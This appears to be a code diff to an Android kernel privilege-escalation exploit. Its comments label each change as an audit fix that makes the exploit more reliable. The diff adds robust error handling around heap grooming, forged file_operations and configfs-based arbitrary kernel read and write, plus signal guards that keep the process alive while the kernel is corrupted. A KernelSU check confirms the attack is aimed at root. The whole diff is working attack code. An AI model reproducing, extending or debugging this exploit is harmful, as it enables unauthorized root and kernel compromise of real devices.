@@ -265,8 +265,24 @@ void init_ashmem_path(void) {
   }
 }
 
+/*
+ * AUDIT C-2/C-3 (round 2, 2026-12-05): this used to be
+ *   return SYSCHK(open(ashmem_path, ...));
+ * SYSCHK expands to pr_error() -> exit(-1) on -1, so the function could never
+ * return a negative fd. That silently killed TWO recovery paths that explicitly
+ * test for fd < 0:
+ *   fops.c:973  `if (fd < 0) { cfi_dirty_seen = 1; ... }`   (50-iteration retry)
+ *   main.c:548  `if (rfd >= 0) { restore } else { park }`   (dead else)
+ * Both are on the "the kernel is pointing at our page, fix it" path, where
+ * exiting is exactly what must not happen. Report the failure; let the caller
+ * decide (they park).
+ */
 int open_ashmem_device(void) {
-  return SYSCHK(open(ashmem_path, O_RDWR | O_CLOEXEC));
+  int fd = open(ashmem_path, O_RDWR | O_CLOEXEC);
+  if (fd < 0) {
+    pr_warning("open_ashmem_device: open(%s) errno=%d\n", ashmem_path, errno);
+  }
+  return fd;
 }
 
 uintptr_t p0_data_alias(uintptr_t image_addr) {
@@ -450,10 +466,24 @@ pid_t clone_child(void) {
 }
 
 pid_t clone_leak_child(void) {
-  pid_t child = SYSCHK(syscall(SYS_clone, SIGCHLD, NULL, NULL, NULL, 0));
+  /*
+   * AUDIT P-5 (round 4, 2026-12-12): was SYSCHK(syscall(SYS_clone, ...)),
+   * i.e. an implicit pr_error() -> exit. This is reached from the pipe-page
+   * CHILD, inside the fake-fops window, so a clone() failure (EAGAIN on
+   * /proc/sys/kernel/threads-max under load — realistic, the exploit already
+   * owns dozens of threads) must NOT kill the process.
+   */
+  pid_t child = (pid_t)syscall(SYS_clone, SIGCHLD, NULL, NULL, NULL, 0);
+  if (child < 0) {
+    pr_warning("clone_leak_child: clone() failed errno=%d\n", errno);
+    fsync(STDERR_FILENO);
+    return -1;
+  }
   if (child == 0) {
     kernelsnitch_find_collisions(ks);
-    exit(0);
+    /* _exit, not exit: forked child, must not run the parent's atexit
+     * handlers or flush inherited stdio buffers. */
+    _exit(0);
   }
   return child;
 }
@@ -461,15 +491,44 @@ pid_t clone_leak_child(void) {
 int open_memfd(pid_t child) {
   char path[64];
   snprintf(path, sizeof(path), "/proc/%d/mem", child);
-  return SYSCHK(open(path, O_RDONLY));
+  /*
+   * AUDIT P-5 (round 4, 2026-12-12): was SYSCHK(open(...)) — an implicit
+   * pr_error() -> exit. Called from the pipe-page CHILD, where a fatal exit
+   * kills the groom while the parent still holds a fake *ashmem_misc.fops,
+   * and from prepare_ctxs() during setup. Return -1; callers cope:
+   * close_ctx_memfds() only closes fds > 0, and pipe.c's child reports it.
+   */
+  int fd = open(path, O_RDONLY);
+  if (fd < 0) {
+    pr_warning("open_memfd: open(%s) failed errno=%d\n", path, errno);
+    fsync(STDERR_FILENO);
+  }
+  return fd;
 }
 
 void kill_child(pid_t child) {
   if (child <= 0) {
     return;
   }
-  SYSCHK(kill(child, SIGKILL));
-  SYSCHK(waitpid(child, NULL, 0));
+  /*
+   * AUDIT P-8 / M-10 (round 4, 2026-12-12): was
+   *   SYSCHK(kill(child, SIGKILL)); SYSCHK(waitpid(child, NULL, 0));
+   * Both exit(-1) on failure, and both failures are ordinary races:
+   * kill() returns ESRCH when the child already exited (PR_SET_PDEATHSIG plus
+   * the child's own _exit(0) make that the common case), and waitpid()
+   * returns ECHILD/EINTR for the same reason. This helper runs dozens of times
+   * per groom, from the pipe CHILD too, so a lost race must not abort the run.
+   */
+  if (kill(child, SIGKILL) != 0 && errno != ESRCH) {
+    pr_warning("kill_child: kill(%d) failed errno=%d\n", (int)child, errno);
+    fsync(STDERR_FILENO);
+  }
+  while (waitpid(child, NULL, 0) < 0) {
+    if (errno == EINTR) {
+      continue;
+    }
+    break; /* ECHILD: already reaped (or never our child) */
+  }
 }
 
 void close_reclaim_sockets(void) {
@@ -517,9 +576,37 @@ void cleanup_page_prepare_state(void) {
 
 int clone_memfd(void) {
   pid_t child = clone_child();
+  /* AUDIT P-5 (round 4): open_memfd() can now return -1; do not hand a
+   * negative fd to callers as if it were valid. */
   int fd = open_memfd(child);
   kill_child(child);
+  if (fd < 0) {
+    pr_warning("clone_memfd: could not open /proc/%d/mem errno=%d\n",
+               (int)child, errno);
+    fsync(STDERR_FILENO);
+  }
   return fd;
+}
+
+/*
+ * AUDIT P-7 (round 4, 2026-12-12): kernelsnitch/utils.h's pin_to_core() is
+ * `static inline` and SYSCHK()s sched_setaffinity, so it inlines a
+ * printf + exit(-1) into EVERY caller. That is acceptable during early setup,
+ * but not inside the dirty window (prepare_kernel_page is reachable from
+ * fops.c:311's retry), where an exit leaves *ashmem_misc.fops dangling.
+ *
+ * This variant reports and continues: CPU affinity is a latency optimisation
+ * for the heap groom, not a correctness requirement.
+ */
+void pin_to_core_soft(size_t core) {
+  cpu_set_t cpuset;
+  CPU_ZERO(&cpuset);
+  CPU_SET(core, &cpuset);
+  if (sched_setaffinity(0, sizeof(cpu_set_t), &cpuset) != 0) {
+    pr_warning("pin_to_core_soft: sched_setaffinity(%zu) failed errno=%d — "
+               "continuing unpinned\n", core, errno);
+    fsync(STDERR_FILENO);
+  }
 }
 
 void prepare_ctxs(void) {
@@ -777,9 +864,17 @@ uintptr_t prepare_kernel_page(int payload_mode) {
 
   skb_buf = malloc(SKB_SEND_SIZE);
   if (!skb_buf) {
-    pr_error("prepare_kernel_page: skb_buf malloc OOM size=%zu\n",
-             (size_t)SKB_SEND_SIZE);
-    _exit(1);
+    /*
+     * AUDIT P-7/P-8 (round 4, 2026-12-12): was pr_error() -> exit(-1) followed
+     * by an unreachable _exit(1). prepare_kernel_page() is reachable from
+     * fops.c:311's retry INSIDE the fake-fops window, and it already has a
+     * "return 0 = failure" contract that every caller honours.
+     */
+    pr_warning("prepare_kernel_page: skb_buf malloc OOM size=%zu — "
+               "reporting failure\n", (size_t)SKB_SEND_SIZE);
+    fsync(STDERR_FILENO);
+    cleanup_page_prepare_state();
+    return 0;
   }
   memset(skb_buf, 0x41, SKB_SEND_SIZE);
 
@@ -822,7 +917,16 @@ uintptr_t prepare_kernel_page(int payload_mode) {
   for (size_t i = 0; i < spray_ctx.mm_cnt; i++) {
     kill_child(spray_ctx.childs[i]);
   }
-  SYSCHK(waitpid(child_leak, NULL, 0));
+  /*
+   * AUDIT P-8/M-10 (round 4, 2026-12-12): was SYSCHK(waitpid(...)) — exit(-1)
+   * on EINTR, an ordinary condition. Retry, and only give up on a real error.
+   */
+  while (waitpid(child_leak, NULL, 0) < 0) {
+    if (errno == EINTR) {
+      continue;
+    }
+    break; /* ECHILD: already reaped, nothing to wait for */
+  }
 
   if (!kernelsnitch_found_collisions(ks)) {
     pr_warning("KernelSnitch collision finding failed\n");
@@ -859,7 +963,54 @@ uintptr_t prepare_kernel_page(int payload_mode) {
     return 0;
   }
 
-  SYSCHK(socketpair(AF_UNIX, SOCK_STREAM, 0, reclaim_sv));
+  /*
+   * AUDIT P-8 (round 4, 2026-12-12): was SYSCHK(socketpair(...)) — exit(-1).
+   * prepare_kernel_page() has a "return 0 = failure" contract that all callers
+   * honour, so report it the normal way. This function IS reachable from
+   * fops.c:311's retry inside the dirty window.
+   */
+  if (socketpair(AF_UNIX, SOCK_STREAM, 0, reclaim_sv) != 0) {
+    pr_warning("prepare_kernel_page: reclaim socketpair failed errno=%d\n",
+               errno);
+    fsync(STDERR_FILENO);
+    kernelsnitch_cleanup(ks);
+    ks = NULL;
+    cleanup_page_prepare_state();
+    return 0;
+  }
+  /*
+   * AUDIT M1 (2026-12-05): this socketpair PINS the fake fops/task page (the
+   * queued skb lives on its receive queue). The pselect route calls
+   * dup2(read_fd, fd) over every fd bit set by the waiter words, and those
+   * words are kernel pointers whose bits spill across the whole 0..319 range.
+   * If reclaim_sv landed in that range it would be closed and the page freed
+   * underneath the PI walk → panic.
+   *
+   * Move both ends above PSELECT_ROUTE_NFDS so they can never be clobbered.
+   * (Their exact numbers depend on how many memfds are open at this point,
+   * so relying on "it happens to land high" is not a guarantee.)
+   */
+  {
+    int hi0 = fcntl(reclaim_sv[0], F_DUPFD, 400);
+    int hi1 = fcntl(reclaim_sv[1], F_DUPFD, 400);
+    if (hi0 >= 400 && hi1 >= 400) {
+      close(reclaim_sv[0]);
+      close(reclaim_sv[1]);
+      reclaim_sv[0] = hi0;
+      reclaim_sv[1] = hi1;
+    } else {
+      /* Could not relocate: close the extra dups and keep the originals.
+       * The pselect route logs a warning if it would touch them. */
+      if (hi0 >= 0) {
+        close(hi0);
+      }
+      if (hi1 >= 0) {
+        close(hi1);
+      }
+      pr_warning("prepare_kernel_page: could not relocate reclaim_sv "
+                 "(%d,%d) above 400\n", reclaim_sv[0], reclaim_sv[1]);
+    }
+  }
   int sndbuf = 1 << 20;
   setsockopt(reclaim_sv[0], SOL_SOCKET, SO_SNDBUF, &sndbuf, sizeof(sndbuf));
   int reclaim_flags = fcntl(reclaim_sv[0], F_GETFL, 0);
@@ -867,7 +1018,17 @@ uintptr_t prepare_kernel_page(int payload_mode) {
     fcntl(reclaim_sv[0], F_SETFL, reclaim_flags | O_NONBLOCK);
   }
   int pcp_shaping_sv[2];
-  SYSCHK(socketpair(AF_UNIX, SOCK_STREAM, 0, pcp_shaping_sv));
+  /* AUDIT P-8 (round 4): was SYSCHK(socketpair(...)) — exit(-1). */
+  if (socketpair(AF_UNIX, SOCK_STREAM, 0, pcp_shaping_sv) != 0) {
+    pr_warning("prepare_kernel_page: pcp shaping socketpair failed errno=%d\n",
+               errno);
+    fsync(STDERR_FILENO);
+    close_reclaim_sockets();
+    kernelsnitch_cleanup(ks);
+    ks = NULL;
+    cleanup_page_prepare_state();
+    return 0;
+  }
 
   struct iovec iov;
   memset(&iov, 0, sizeof(iov));
@@ -879,34 +1040,73 @@ uintptr_t prepare_kernel_page(int payload_mode) {
   msg.msg_iov = &iov;
   msg.msg_iovlen = 1;
 
-  SYSCHK(sendmsg(pcp_shaping_sv[0], &msg, 0));
+  /* AUDIT P-8 (round 4): was SYSCHK(sendmsg(...)) — exit(-1) in the dirty
+   * window. Return the documented failure value instead. */
+  if (sendmsg(pcp_shaping_sv[0], &msg, 0) < 0) {
+    pr_warning("prepare_kernel_page: pcp shaping sendmsg failed errno=%d\n",
+               errno);
+    fsync(STDERR_FILENO);
+    close(pcp_shaping_sv[0]);
+    close(pcp_shaping_sv[1]);
+    close_reclaim_sockets();
+    kernelsnitch_cleanup(ks);
+    ks = NULL;
+    cleanup_page_prepare_state();
+    return 0;
+  }
 
-  pin_to_core(CORE);
+  pin_to_core_soft(CORE);
   sched_yield();
   sched_yield();
   sched_yield();
   sched_yield();
+  /*
+   * AUDIT P-7/P-8 (round 4, 2026-12-12): this whole sequence was SYSCHK(close())
+   * — every one an exit(-1). The closes ARE load-bearing (they free the pages
+   * the skb will reclaim), so failures are reported, but they must not kill the
+   * process: prepare_kernel_page() is reachable from fops.c:311's retry inside
+   * the fake-fops window, and the remaining closes must still run.
+   */
+  int close_fail = 0;
   for (size_t i = 0; i < pre_ctx.mm_cnt; i++) {
-    SYSCHK(close(pre_ctx.memfds[i]));
+    if (close(pre_ctx.memfds[i]) != 0 && errno != EBADF) {
+      close_fail++;
+    }
     pre_ctx.memfds[i] = -1;
   }
   for (size_t i = 0; i < post_ctx.mm_cnt - 1; i++) {
-    SYSCHK(close(post_ctx.memfds[i]));
+    if (close(post_ctx.memfds[i]) != 0 && errno != EBADF) {
+      close_fail++;
+    }
     post_ctx.memfds[i] = -1;
   }
   for (size_t i = 0; i < spray_ctx.mm_cnt; i += mm_objs_per_slab) {
-    SYSCHK(close(spray_ctx.memfds[i]));
+    if (close(spray_ctx.memfds[i]) != 0 && errno != EBADF) {
+      close_fail++;
+    }
     spray_ctx.memfds[i] = -1;
   }
 
-  SYSCHK(close(pcp_shaping_sv[0]));
-  SYSCHK(close(pcp_shaping_sv[1]));
+  if (close(pcp_shaping_sv[0]) != 0 && errno != EBADF) {
+    close_fail++;
+  }
+  if (close(pcp_shaping_sv[1]) != 0 && errno != EBADF) {
+    close_fail++;
+  }
+  pcp_shaping_sv[0] = pcp_shaping_sv[1] = -1;
   sched_yield();
   sched_yield();
   sched_yield();
   sched_yield();
-  SYSCHK(close(memfd_leak));
+  if (close(memfd_leak) != 0 && errno != EBADF) {
+    close_fail++;
+  }
   memfd_leak = -1;
+  if (close_fail) {
+    pr_warning("prepare_kernel_page: %d memfd close(s) failed errno=%d — the "
+               "heap groom may not be exact, continuing\n", close_fail, errno);
+    fsync(STDERR_FILENO);
+  }
   for (int i = 0; i < SKB_RECLAIM_SENDS; i++) {
     errno = 0;
     ssize_t sent = sendmsg(reclaim_sv[0], &msg, MSG_DONTWAIT);
@@ -918,7 +1118,13 @@ uintptr_t prepare_kernel_page(int payload_mode) {
   ks = NULL;
 
   for (size_t i = 0; i < prepare_ctx.mm_cnt; i++) {
-    SYSCHK(close(prepare_ctx.memfds[i]));
+    /* AUDIT P-8 (round 4): was SYSCHK(close(...)) — exit(-1). The page is
+     * already prepared here; a stray EBADF must not discard it. */
+    if (close(prepare_ctx.memfds[i]) != 0 && errno != EBADF) {
+      pr_warning("prepare_kernel_page: close(prepare_ctx.memfds[%zu]) "
+                 "errno=%d\n", i, errno);
+      fsync(STDERR_FILENO);
+    }
     prepare_ctx.memfds[i] = -1;
     kill_child(prepare_ctx.childs[i]);
   }
@@ -1036,6 +1242,20 @@ int is_direct_ptr(uintptr_t value) {
   return value >= DIRECT_MAP_BASE && value < DIRECT_MAP_END;
 }
 
+/*
+ * AUDIT M (2026-12-05): is_direct_ptr() cannot distinguish a genuine physmap
+ * HEAP page from the physmap alias of the kernel image itself
+ * (p0_data_alias(...) produces 0xffffff80xxxxxxxx, which is inside
+ * [DIRECT_MAP_BASE, DIRECT_MAP_END)). The project's iron rule is "image
+ * (including its alias) → configfs; slab/heap → pipe", and a pipe read of an
+ * image page panics. Callers that want "heap only" must exclude the alias
+ * range explicitly, which is what this predicate is for.
+ */
+int is_image_alias_ptr(uintptr_t value) {
+  uintptr_t lo = p0_data_alias(KIMAGE_TEXT_BASE);
+  return value >= lo && value < lo + SG_KIMAGE_SPAN;
+}
+
 uint64_t kernel_read64(int fd, uintptr_t target) {
   uint64_t value = 0;
   ssize_t n = kernel_read_data(fd, target, &value, sizeof(value));
@@ -1045,10 +1265,230 @@ uint64_t kernel_read64(int fd, uintptr_t target) {
   return value;
 }
 
+/*
+ * AUDIT (2026-12-05): the configfs fake-fops primitive has NO intrinsic
+ * length limit — the request length is encoded into the ppos and handed to
+ * copy_to_iter/copy_from_iter. Exceeding the target's slab object size makes
+ * HARDENED_USERCOPY abort (usercopy_abort → panic_on_oops), which is exactly
+ * why secureguard.c caps its chunks at 2696 and pipe.c reads slabs 256 bytes
+ * at a time. Enforce a documented ceiling here so a new caller cannot
+ * silently reintroduce the panic, and reject len==0 / >u32 (the size field
+ * is a u32 in the forged configfs_buffer and would truncate).
+ */
+#define CFG_MAX_XFER 2696
+
+static int cfg_len_ok(size_t len) {
+  if (len == 0) {
+    pr_warning("configfs: refusing zero-length transfer\n");
+    return 0;
+  }
+  if (len > CFG_MAX_XFER) {
+    pr_warning("configfs: refusing %zu-byte transfer (max %d; larger copies "
+               "cross slab objects and trip HARDENED_USERCOPY)\n",
+               len, CFG_MAX_XFER);
+    return 0;
+  }
+  if (len > 0xffffffffu) {
+    pr_warning("configfs: refusing %zu-byte transfer (size field is u32)\n",
+               len);
+    return 0;
+  }
+  return 1;
+}
+
 ssize_t kernel_write_data(int fd, uintptr_t target, const void *data, size_t len) {
+  if (!cfg_len_ok(len)) {
+    errno = EINVAL;
+    return -1;
+  }
   return configfs_write_once(fd, target, data, len);
 }
 
 ssize_t kernel_read_data(int fd, uintptr_t target, void *data, size_t len) {
+  if (!cfg_len_ok(len)) {
+    errno = EINVAL;
+    return -1;
+  }
   return configfs_read_once(fd, target, data, len);
+}
+
+/* ---------------------------------------------------------------------------
+ * AUDIT C-1/C-2/C-3 (2026-12-05, round 2): "never exit with a dirty kernel".
+ *
+ * pr_error() is `printf + exit(-1)` and never returns. The first fix round put
+ * pr_error() in FRONT of the rollback on five paths, so the rollback was dead
+ * code and the process exited with *ashmem_misc.fops still pointing at a page
+ * that the kernel then recycled -> dangling file_operations -> PANIC_ON_OOPS.
+ * The assembly confirmed it: `sleep(3600)` was not emitted at all.
+ *
+ * Invariant from here on: once the kernel may be in a state that only this
+ * process can fix, we must NOT exit. We park. The operator reboots. A parked
+ * process is irritating; a dangling fops table is a bricked phone.
+ *
+ * park_forever() is deliberately trivial: no malloc, no FILE*, no printf after
+ * the first message, so it is safe from a signal handler and from any thread.
+ * ------------------------------------------------------------------------- */
+void park_forever(const char *why) {
+  static volatile sig_atomic_t announced;
+  if (!announced) {
+    announced = 1;
+    /* write(2) is async-signal-safe; dprintf is not. */
+    const char *pre = "\n[!] PARKED — DO NOT CTRL-C. Reboot the device.\n[!] ";
+    const char *post = "\n[!] Exiting now would leave the kernel with a "
+                       "dangling pointer (panic on next use).\n";
+    (void)!write(STDERR_FILENO, pre, strlen(pre));
+    (void)!write(STDERR_FILENO, why, strlen(why));
+    (void)!write(STDERR_FILENO, post, strlen(post));
+    (void)fsync(STDERR_FILENO);
+  }
+  for (;;) {
+    sleep(3600);
+  }
+}
+
+/* ---------------------------------------------------------------------------
+ * AUDIT C-4 (2026-12-05, round 2): the fake-fops window is tens of seconds
+ * wide (pselect -> pipe physrw -> secureguard -> UMH). A SIGINT (Ctrl-C),
+ * SIGTERM (the documented `timeout 115` wrapper), SIGHUP or SIGPIPE during it
+ * kills the process exactly like the dead pr_error() paths above: the sprayed
+ * page is freed while *misc.fops still points into it.
+ *
+ * We do not try to "clean up" from a handler (that would race the main flow).
+ * We simply refuse to die: record the signal, then park until reboot.
+ * ------------------------------------------------------------------------- */
+static volatile sig_atomic_t g_fatal_signal;
+/* AUDIT C-4 (round 2): guards are installed early but only ARMED once the
+ * kernel may actually be dirty. Before that point the documented
+ * `timeout 115` / Ctrl-C behaviour (kill the run) is preserved — parking a
+ * clean process would only confuse the operator. */
+static volatile sig_atomic_t g_guard_armed;
+
+static void fatal_signal_handler(int sig) {
+  g_fatal_signal = sig;
+  if (!g_guard_armed) {
+    /* Kernel is still clean: behave exactly like the default disposition so
+     * `timeout 115`, Ctrl-C and the launcher's SIGTERM keep working. */
+    struct sigaction sa;
+    memset(&sa, 0, sizeof(sa));
+    sa.sa_handler = SIG_DFL;
+    sigemptyset(&sa.sa_mask);
+    (void)sigaction(sig, &sa, NULL);
+    (void)raise(sig);
+    return;
+  }
+  const char *m = "\n[!] caught fatal signal while the kernel may be dirty — "
+                  "parking instead of exiting.\n[!] Reboot the device.\n";
+  (void)!write(STDERR_FILENO, m, strlen(m));
+  for (;;) {
+    sleep(3600);
+  }
+}
+
+void install_crash_guards(void) {
+  static int done;
+  if (done) {
+    return;
+  }
+  done = 1;
+  struct sigaction sa;
+  memset(&sa, 0, sizeof(sa));
+  sa.sa_handler = fatal_signal_handler;
+  sigemptyset(&sa.sa_mask);
+  sa.sa_flags = 0; /* deliberately no SA_RESTART: we trap and park */
+  const int sigs[] = {SIGINT, SIGTERM, SIGHUP, SIGPIPE, SIGQUIT};
+  for (size_t i = 0; i < sizeof(sigs) / sizeof(sigs[0]); i++) {
+    (void)sigaction(sigs[i], &sa, NULL);
+  }
+}
+
+/* Called immediately before the destructive *ashmem_misc.fops write. From
+ * here until restore_real_fops_or_park() verifies the real table, the process
+ * must not die. */
+void arm_kernel_dirty_guard(void) {
+  g_guard_armed = 1;
+  pr_warning("crash guard ARMED — SIGINT/SIGTERM/SIGHUP/SIGPIPE/SIGQUIT now "
+             "park instead of exiting until misc.fops is verified restored\n");
+  fsync(STDERR_FILENO);
+}
+
+void disarm_kernel_dirty_guard(void) {
+  g_guard_armed = 0;
+}
+
+int crash_guard_signal(void) { return (int)g_fatal_signal; }
+
+/*
+ * AUDIT H-2/H-4 (round 2, 2026-12-05): "is module X loaded?" used a single
+ * read(fd, buf, 8191) of /proc/modules. seq_file returns at most the requested
+ * count, so on a device with many modules the list is TRUNCATED and a module
+ * that sorts late is simply not found — a false "KSU is not loaded" that makes
+ * a working exploit report ROOT 失败. (Measured on this SKU: /proc/modules is
+ * ~50 KiB; "kernelsu" happens to be the first line today, which is luck, not a
+ * guarantee.)
+ *
+ * Stream the whole file in chunks and match line-oriented, bounded so a wedged
+ * seq_file cannot spin us forever.
+ */
+int proc_modules_has(const char *name) {
+  if (!name || !name[0]) {
+    return 0;
+  }
+  int fd = open("/proc/modules", O_RDONLY | O_CLOEXEC);
+  if (fd < 0) {
+    return 0;
+  }
+  const size_t kChunk = 8192;
+  const size_t kMaxTotal = 1u << 20; /* 1 MiB ceiling */
+  char buf[8192 + 1];
+  size_t name_len = strlen(name);
+  /* carry[0..carry_len) holds an unterminated line fragment */
+  char carry[256];
+  size_t carry_len = 0;
+  size_t total = 0;
+  int found = 0;
+  carry[0] = '\0';
+
+  while (!found && total < kMaxTotal) {
+    ssize_t n = read(fd, buf, kChunk);
+    if (n <= 0) {
+      if (n < 0 && errno == EINTR) {
+        continue;
+      }
+      break;
+    }
+    total += (size_t)n;
+    buf[n] = '\0';
+    const char *p = buf;
+    while (*p && !found) {
+      const char *nl = strchr(p, '\n');
+      size_t seg_len = nl ? (size_t)(nl - p) : strlen(p);
+      if (carry_len + seg_len < sizeof(carry)) {
+        memcpy(carry + carry_len, p, seg_len);
+        carry_len += seg_len;
+        carry[carry_len] = '\0';
+      } else {
+        carry[0] = '\0';
+        carry_len = 0;
+      }
+      if (nl) {
+        /* complete line in carry: match the module-name field (first token) */
+        if (carry_len >= name_len &&
+            strncmp(carry, name, name_len) == 0 &&
+            (carry[name_len] == ' ' || carry[name_len] == '\t' ||
+             carry[name_len] == '\0')) {
+          found = 1;
+        } else if (strstr(carry, name) != NULL) {
+          /* fallback: accept a substring hit anywhere on the line */
+          found = 1;
+        }
+        carry[0] = '\0';
+        carry_len = 0;
+        p = nl + 1;
+      } else {
+        break; /* partial line: keep in carry, wait for the next chunk */
+      }
+    }
+  }
+  close(fd);
+  return found;
 }
